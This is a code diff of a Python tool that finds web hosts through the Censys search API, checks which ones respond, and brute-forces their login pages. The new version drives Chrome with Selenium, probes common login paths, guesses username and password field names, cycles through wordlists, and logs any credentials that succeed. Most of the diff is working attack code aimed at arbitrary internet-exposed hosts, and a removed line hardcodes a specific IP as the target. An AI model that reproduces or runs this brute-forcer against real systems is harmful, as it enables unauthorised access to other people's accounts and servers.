@@ -3,11 +3,18 @@ import requests
 import pandas as pd
 import threading
 import urllib3
+from selenium import webdriver
+from selenium.webdriver.common.by import By
+from selenium.webdriver.common.keys import Keys
+from selenium.webdriver.support.ui import WebDriverWait
+from selenium.webdriver.support import expected_conditions as EC
+from selenium.common.exceptions import TimeoutException, WebDriverException
 import time
-import random
+from selenium.webdriver.chrome.options import Options
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 # Initialize Censys Search API client
+
 def initialize_client():
     """
     Initialize the Censys Search API client.
@@ -120,7 +127,7 @@ def save_to_excel(alive, vulnerable):
     except Exception as e:
         print(f"An error occurred while saving to Excel: {e}")
 
-#checks which ips are alive
+# to check which urls are alive
 def check_alive_ips(ips):
     """
     Checks which IPs are alive by sending a GET request to each IP.
@@ -153,11 +160,11 @@ def check_alive_ips(ips):
         try:
             response = requests.get(f'http://{ip}', timeout=2)
             if response.status_code == 200:
-                print(f"Alive IP: {ip}")
+                print(f"Alive URL: {ip}")
                 with lock:  # Lock the section where we append to the list
                     alive_ips.append(ip)  # Append to the alive_ips list
         except requests.RequestException:
-            print(f"Dead IP: {ip}")
+            print(f"Dead URL: {ip}")
 
     threads = []
     for ip in ips:
@@ -171,112 +178,181 @@ def check_alive_ips(ips):
     
     return alive_ips  
 
-def brute_force_login(ip_list, username_file, password_file, username_fields, password_fields, success_messages, error_messages, action_paths, num_threads=1000, delay=0.5):
-    """
-    Attempts to brute-force login using usernames and passwords from provided files, targeting multiple IPs and checking against multiple success and error messages.
-    
-    Args:
-    - ip_list (list): List of IP addresses to target.
-    - username_file (str): Filename containing usernames to attempt.
-    - password_file (str): Filename containing passwords to attempt.
-    - username_fields (list): List of potential username field names.
-    - password_fields (list): List of potential password field names.
-    - success_messages (list): List of success messages indicating a successful login.
-    - error_messages (list): List of error messages indicating a failed login.
-    - action_paths (list): List of potential action paths for the POST request.
-    - num_threads (int): Number of threads to use for the brute-force attack.
-    - delay (float): Delay in seconds between each request to avoid overloading the server.
+# Function to handle login attempts
+def brute_force_login(ip_list, login_paths, username_fields, password_fields, username_file, password_file, success_paths=None, batch_size=8):
 
-    Returns:
-    - list of dicts: Each dict contains 'ip', 'username', and 'password' for successful logins.
-    """
-    
-    # Load usernames and passwords from files
-    try:
-        with open(username_file, 'r') as ufile:
-            username_list = [line.strip() for line in ufile.readlines()]
-        with open(password_file, 'r') as pfile:
-            password_list = [line.strip() for line in pfile.readlines()]
-    except FileNotFoundError as e:
-        print(f"Error: {e}")
-        return []
+    if success_paths is None:
+        success_paths = [
+            "/dashboard",
+            "/home",
+            "/profile",
+            "/account",
+            "/user/home",
+            "/admin",
+            "/welcome",
+            "/secure",
+            "/main",
+            "/my-account"
+        ]
 
-    # Create a list for user-pass-IP combinations
-    credentials_list = [(ip, username, password) for ip in ip_list for username in username_list for password in password_list]
+    # Read the username and password files
+    with open(username_file, 'r') as f:
+        usernames = f.read().splitlines()
 
-    # Create a lock for safe access to the credentials list and successful logins
-    credentials_lock = threading.Lock()
-    success_lock = threading.Lock()
+    with open(password_file, 'r') as f:
+        passwords = f.read().splitlines()
 
-    # List to hold successful login attempts
+    # List to store successful login data
     successful_logins = []
 
-    # Function to find form fields by checking the HTML content
-    def find_form_fields(html, username_fields, password_fields):
-        found_username_field = next((u_field for u_field in username_fields if u_field in html), None)
-        found_password_field = next((p_field for p_field in password_fields if p_field in html), None)
-        return found_username_field, found_password_field
+    # Function to ping the login path
+    def ping_login_path(ip, path):
+        for s in success_paths:
+            if s in ip:
+                print(f"Valid login path found: {ip}")
+                return ip
+                
+        url_http = f"http://{ip}/{path}"
+        url_https = f"https://{ip}/{path}"
+        try:
+            # Try HTTPS first
+            response = requests.get(url_https, timeout=2)
+            if response.status_code == 200:
+                print(f"Valid login path found: {url_https}")
+                return url_https
+        except requests.RequestException as e:
+            print(f"Error accessing HTTPS {url_https}: {e}")
 
-    # Function to attempt a login on a specific IP
-    def attempt_login():
-        while True:
-            with credentials_lock:
-                if not credentials_list:
-                    break  # Exit the loop if the list is empty
-                ip, username, password = credentials_list.pop()  # Get a credential tuple safely
+        try:
+            # Fall back to HTTP
+            response = requests.get(url_http, timeout=2)
+            if response.status_code == 200:
+                print(f"Valid login path found: {url_http}")
+                return url_http
+        except requests.RequestException as e:
+            print(f"Error accessing HTTP {url_http}: {e}")
 
-            # Send a GET request to the login page to retrieve the HTML form
-            for action_path in action_paths:
-                url = f"https://{ip}/{action_path}/"
+        return None
+
+    # Function to attempt brute force on a specific login URL
+    def attempt_brute_force(ip, login_url, usr, stop_event):
+        driver = webdriver.Chrome()
+        try:
+            driver.get(login_url)
+            WebDriverWait(driver, 10).until(EC.presence_of_element_located((By.TAG_NAME, "body")))
+
+            username_field, password_field = None, None
+            for u_field in username_fields:
+                if username_field != None:
+                    break
+                for p_field in password_fields:
+                    try:
+                        username_input = WebDriverWait(driver, 2).until(
+                            EC.presence_of_element_located((By.NAME, u_field))
+                        )
+                        password_input = WebDriverWait(driver, 2).until(
+                            EC.presence_of_element_located((By.NAME, p_field))
+                        )
+                        if username_input and password_input:
+                            print(f"Username field found: {u_field}, Password field found: {p_field} on {login_url}")
+                            username_field = u_field
+                            password_field = p_field
+                            break
+                    except TimeoutException:
+                        continue
+
+            if not username_field or not password_field:
+                print(f"Failed to find login fields on {login_url}")
+                return
+
+            for pwd in passwords:
+                if stop_event.is_set():
+                    return
+                
                 try:
-                    response = requests.get(url, timeout=10)
+                    driver.get(login_url)
+                    username = WebDriverWait(driver, 10).until(EC.presence_of_element_located((By.NAME, username_field)))
+                    password = WebDriverWait(driver, 10).until(EC.presence_of_element_located((By.NAME, password_field)))
 
-                    if response.status_code != 200:
-                        print(f"Failed to fetch login page from {ip}, status code: {response.status_code}")
-                        break  # Break out of the loop for this IP if an error occurs
+                    username.send_keys(usr)
+                    password.send_keys(pwd)
+                    print(usr, pwd)
 
-                    # Find username/password fields
-                    found_username_field, found_password_field = find_form_fields(response.text, username_fields, password_fields)
+                    try:
+                        login_button = driver.find_element(By.XPATH, "//button[@type='submit']")
+                        login_button.click()
+                    except:
+                        password.send_keys(Keys.ENTER)
 
-                    # If fields are found, attempt to log in
-                    if found_username_field and found_password_field:
-                        payload = {
-                            found_username_field: username,
-                            found_password_field: password
-                        }
-                        login_response = requests.post(url, data=payload, timeout=10)
+                    time.sleep(1)
 
-                        # Check for success
-                        if any(success_msg in str(login_response.text) for success_msg in success_messages):
-                            # Store successful login
-                            with success_lock:
-                                successful_logins.append({
-                                    'ip': ip,
-                                    'username': username,
-                                    'password': password
-                                })
-                            print(f"Success! IP: {ip} | Username: {username} | Password: {password}")
+                    for success in success_paths:
+                        if success in driver.current_url:
+                            print(f"Successful login for IP: {ip}, username: {usr}, password: {pwd}")
+                            successful_logins.append({
+                                "ip": ip,
+                                "path": login_url,
+                                "username_field": username_field,
+                                "password_field": password_field,
+                                "username": usr,
+                                "password": pwd
+                            })
+                            stop_event.set()
                             return
+                except (TimeoutException, WebDriverException) as e:
+                    print(f"Failed login attempt with {usr}/{pwd} on {login_url}: {e}")
+                    continue
+        except Exception as e:
+            print(f"Error occurred with IP: {ip}, login URL: {login_url}, error: {e}")
+        finally:
+            driver.quit()
 
-                except requests.RequestException as e:
-                    print(f"Error connecting to {ip}: {e}")
-                    break  # Break out of the loop for this IP if an error occurs
+    def handle_ip(ip):
+        stop_event = threading.Event()  # Event to stop threads when a successful login is found
+        
+        for path in login_paths:
+            login_url = ping_login_path(ip, path)
+            if login_url:
+                break
 
-            time.sleep(delay)  # Adjust the delay between requests to avoid overloading the server
+        ts = []
+        for i, usr in enumerate(usernames):
+            th = threading.Thread(target=attempt_brute_force, args=(ip, login_url, usr, stop_event))
+            try:
+                ts.append(th)
+                th.start()
 
-    # Create a pool of threads to run the brute-force attack
+                if (i + 1) % batch_size == 0:
+                    for th in ts:
+                        th.join()
+                    ts.clear()
+
+                if stop_event.is_set():
+                    break
+
+            except Exception as e:
+                print(f"Error with thread: {e}")
+                continue
+
+        for th in ts:
+            th.join()
+
     threads = []
-    for _ in range(min(num_threads, len(credentials_list))):
-        thread = threading.Thread(target=attempt_login)
-        thread.start()
-        threads.append(thread)
+    for i, ip in enumerate(ip_list):
+        t = threading.Thread(target=handle_ip, args=(ip,))
+        threads.append(t)
+        t.start()
 
-    # Wait for all threads to complete
-    for thread in threads:
-        thread.join()
+        if (i + 1) % batch_size == 0:
+            for t in threads:
+                t.join()
+            threads.clear()
 
-    print("Brute-force attack finished.")
-    return successful_logins  # Return the list of successful logins
+    for t in threads:
+        t.join()
+
+    return successful_logins
+
 # ask the required details from the user
 def take_input():
     # Ask the user for the name of the service
@@ -328,110 +404,85 @@ def censys_process():
 
     if client:
         # Query for all HTTP servers
-        results = query(client, host_name,  pages, label, vendor=vendor, ser_name=service_name, region=region)  # Adjust the number of results as needed
 
         username_fields = [
-            'username', 'user', 'email', 'login', 'user_login', 'user_name', 'login_id',
-            'user_id', 'uid', 'login_name', 'identifier', 'user_email', 'account', 
-            'user_identifier', 'login_user', 'member', 'email_address', 'useraccount', 
-            'uname', 'name', 'account_name', 'signin', 'user_name_login','txtUserName'
+            'username',
+            'adminUser',
+            'user-name'
+            "user",
+            "login",
+            "email",
+            "user_name",
+            "user_login",
+            "email_address",
+            "uname",
+            "user-id",
+            "userid",
+            "u_name",
+            "userId",
+            "log",
+            "login_id",
+            "inputEmail"
         ]
 
         password_fields = [
-            'password', 'pass', 'pwd', 'user_password', 'passwd', 'login_password', 
-            'user_pass', 'account_password', 'auth_pass', 'auth_password', 'secret',
-            'user_secret', 'login_pass', 'userpwd', 'member_password', 'passw', 'pw',
-            'user_pw','txtPassword'
+            'password',
+            'adminPassword',
+            'user-password',
+            "pass",
+            "passwd",
+            "pwd",
+            "user_pass",
+            "passwrd",
+            "user_password",
+            "login_password",
+            "userpass",
+            "inputPassword",
+            "pwd1",
+            "passcode",
+            "userpwd",
+            "pw",
+            "pword"
         ]
-
-        success_messages = [
-            "You logged into a secure area!",
-            "Welcome",               # Common welcome message after successful login
-            "Dashboard",             # Redirected to a user dashboard
-            "Login successful",      # Explicit success message
-            "You have logged in",    # General success confirmation
-            "Redirecting to account",# Success message with redirect
-            "Logged in successfully",
-            "Sign in successful",
-            "My account",
-            "Profile",
-            "Logout",                # Presence of a logout link means successful login
-            "Successfully authenticated", 
-            "Authentication succeeded",
-            "Account overview",      
-            "Welcome back",
-            "Login completed",
-            "Sign-in success"
-        ]
-
-        error_messages = [
-            "Invalid username",        # Invalid username error
-            "Invalid password",        # Invalid password error
-            "Incorrect login details", # Generic invalid login message
-            "Login failed",            # Explicit login failure
-            "Unauthorized",            # 401 Unauthorized error
-            "Access denied",           # Denied access due to failed credentials
-            "Invalid credentials",     # Invalid user/pass combination
-            "Please try again",        # Retry prompt
-            "Username or password is incorrect",
-            "Invalid email or password",
-            "Wrong username or password",
-            "Your login attempt was not successful", 
-            "Too many failed login attempts",   # May appear after several failures
-            "Account locked",          # After multiple failed attempts
-            "Authentication failed",
-            "Login unsuccessful",
-            "Please check your credentials",
-            "Unable to log in",
-            "Error: invalid login",
-            "Credentials are invalid",
-            "Username not found"
-        ]
-
 
         action_paths = [
-            "authenticate",
             "login",
             "user/login",
             "admin/login",
-            "auth/login",
             "signin",
             "user/signin",
             "admin/signin",
             "session/login",
             "account/login",
-            "login.php",
-            "signin.php",
-            "authenticate",
-            "auth",
-            "login/authenticate",
-            "user/authenticate",
             "loginProcess",
             "user_login",
             "loginForm",
             "adminLogin",
-            "validate",
-            "verify",
-            "checklogin"
         ]
+        
+        results = query(client, host_name,  pages, label, vendor=vendor, ser_name=service_name, region=region)  # Adjust the number of results as needed
 
-        # If results are empty, notify the user
         if not results:
             print("No results found from the Censys query.")
-        ips = []
+            return
+
+        urls = ["practice.expandtesting.com"]
         for page in results:
-            for host in page:
-                if 'ip' in host:
-                    ips.append(host['ip'])
+            for host in page:  
+                if 'dns' in host:
+                    if 'reverse_dns' in host['dns']:
+                        if 'names' in host['dns']['reverse_dns']:
+                            for url in host['dns']['reverse_dns']['names']:
+                                urls.append(url)
 
-        ips = list(set(ips))
+        urls = list(set(urls))
 
-        alive_ips = check_alive_ips(ips)
+        alive_ips = check_alive_ips(urls)
+        
+        vulnerable = brute_force_login(alive_ips, action_paths, username_fields, password_fields, usernames_file, passwords_file)
 
-        vulnerable = brute_force_login(["66.241.125.119"],usernames_file, passwords_file, username_fields, password_fields, success_messages, error_messages, action_paths=action_paths)
-
-        print("Alive IPs: ", alive_ips)
-        print("Vulnerable IPs: ", vulnerable)
+        print("Alive URLs: ", alive_ips)
+        print("Vulnerable URLs: ", vulnerable)
 
         if input("Would you like to save the results to excel files? (y/n): ") == 'y':
             save_to_excel(alive_ips, vulnerable)
